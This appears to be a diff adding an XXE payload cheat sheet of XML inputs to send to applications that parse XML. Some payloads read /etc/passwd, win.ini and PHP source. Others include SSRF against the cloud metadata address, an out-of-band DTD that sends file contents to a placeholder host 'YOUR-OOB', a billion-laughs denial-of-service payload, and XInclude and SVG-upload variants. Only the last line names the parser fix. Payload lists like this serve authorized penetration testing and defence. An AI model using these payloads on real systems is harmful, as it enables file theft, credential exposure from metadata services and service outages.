@@ -1,0 +1,52 @@
+# XML External Entity (XXE). Use where the app parses XML (SOAP, SAML, SVG, DOCX, RSS, API XML).
+# Set Content-Type: application/xml (or text/xml) and send as the request body.
+
+## --- Classic file read ---
+<?xml version="1.0"?>
+<!DOCTYPE root [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>
+<root>&xxe;</root>
+
+## --- Read Windows file ---
+<?xml version="1.0"?>
+<!DOCTYPE root [ <!ENTITY xxe SYSTEM "file:///c:/windows/win.ini"> ]>
+<root>&xxe;</root>
+
+## --- SSRF via XXE ---
+<?xml version="1.0"?>
+<!DOCTYPE root [ <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/"> ]>
+<root>&xxe;</root>
+
+## --- PHP wrapper to read source (base64, avoids XML-breaking chars) ---
+<?xml version="1.0"?>
+<!DOCTYPE root [ <!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=index.php"> ]>
+<root>&xxe;</root>
+
+## --- Blind / OOB XXE (no output shown) — host evil.dtd on YOUR server ---
+<?xml version="1.0"?>
+<!DOCTYPE root [ <!ENTITY % ext SYSTEM "http://YOUR-OOB/evil.dtd"> %ext; ]>
+<root>&send;</root>
+# evil.dtd contents:
+# <!ENTITY % file SYSTEM "file:///etc/passwd">
+# <!ENTITY % eval "<!ENTITY &#x25; send SYSTEM 'http://YOUR-OOB/?x=%file;'>">
+# %eval; %send;
+
+## --- Billion laughs (DoS — be careful, authorized testing only) ---
+<?xml version="1.0"?>
+<!DOCTYPE lolz [
+ <!ENTITY lol "lol">
+ <!ENTITY lol2 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">
+ <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">
+]>
+<lolz>&lol3;</lolz>
+
+## --- XInclude (when you can't control the DOCTYPE but can inject into an element) ---
+<foo xmlns:xi="http://www.w3.org/2001/XInclude">
+ <xi:include parse="text" href="file:///etc/passwd"/>
+</foo>
+
+## --- SVG upload XXE (upload this as an .svg) ---
+<?xml version="1.0"?>
+<!DOCTYPE svg [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>
+
+# Fix: disable DTDs / external entities in the XML parser (FEATURE_SECURE_PROCESSING).
